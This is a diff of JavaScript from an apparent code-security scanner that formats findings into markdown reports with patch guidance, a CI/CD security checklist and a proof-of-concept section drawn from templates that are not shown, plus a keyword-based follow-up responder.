+  if (mode === 'patch') {
+    md += `### 🔧 Automated Hardening Plan & Patch Guidance\n`;
+    activeFindings.slice(0, 8).forEach((f, idx) => {
+      const tpl = CWE_EXPLOIT_TEMPLATES[f.cwe] || {};
+      md += `${idx + 1}. **Line ${f.line || '?'} — \`${f.type}\` (${f.cwe || 'CWE-20'})**\n`;
+      md += `   - **Issue:** ${f.message}\n`;
+      md += `   - **Patch Action:** ${tpl.fix || f.recommendation}\n`;
+      if (f.snippet) md += `   - **Vulnerable Line:** \`${f.snippet}\`\n`;
+    });
+    md += `\n### ✅ CI/CD Security Gate Checklist\n- Enforce zero \`ERROR\` findings via SARIF upload on every Pull Request\n- Enable secret scanning & branch protection\n- Pin dependencies and audit with OSV.dev before release\n`;
+    return md;
+  }
+
+  md += `### 💀 Exploit Vectors & Proof-of-Concept Intelligence\n`;
+  const shownCwes = new Set();
+  activeFindings.slice(0, 8).forEach((f, idx) => {
+    md += `#### ${idx + 1}. [${f.severity}] \`${f.type}\` (${f.cwe || 'CWE-20'} · Line ${f.line || '?'})\n`;
+    md += `- **Risk:** ${f.message}\n`;
+    md += `- **Remediation:** ${f.recommendation}\n`;
+    const tpl = CWE_EXPLOIT_TEMPLATES[f.cwe];
+    if (tpl && !shownCwes.has(f.cwe)) {
+      shownCwes.add(f.cwe);
+      md += `- **Proof-of-Concept Vector:**\n\n${tpl.poc}\n\n`;
+    }
+  });
+  return md;
+}
+
+function answerLocalSecurityFollowup(question, findings) {
+  const q = (question || '').toLowerCase();
+  const top = (findings && findings[0]) || null;
+  let resp = `**Local Security Co-Pilot Response:**\n\n`;
+  if (q.includes('fix') || q.includes('patch') || q.includes('remediat')) {
+    resp += (findings || []).slice(0, 5).map((f, i) => `${i + 1}. **${f.type} (Line ${f.line || '?'}):** ${f.recommendation}`).join('\n')
+      || 'Ensure strict input validation, parameterized queries, and environment-stored secrets.';
+  } else if (q.includes('poc') || q.includes('exploit') || q.includes('attack')) {
+    const tpl = top && CWE_EXPLOIT_TEMPLATES[top.cwe];
+    resp += tpl ? `Primary Exploit Vector for **${top.cwe}**:\n\n${tpl.poc}` : 'Review the attack vectors listed above for each flagged CWE.';
+  } else {
+    resp += `Current scan detected **${(findings || []).length}** finding(s). Prioritize fixing \`ERROR\`-level issues first: ` +
+      ((findings || []).filter(f => f.severity === 'ERROR').slice(0, 3).map(f => `\`${f.type}\` (Line ${f.line || '?'})`).join(', ') || 'none detected') +
+      '. Add a Gemini or OpenRouter API key in **AI Key Settings** for conversational LLM Q&A.';
+  }
+  return resp;
 }
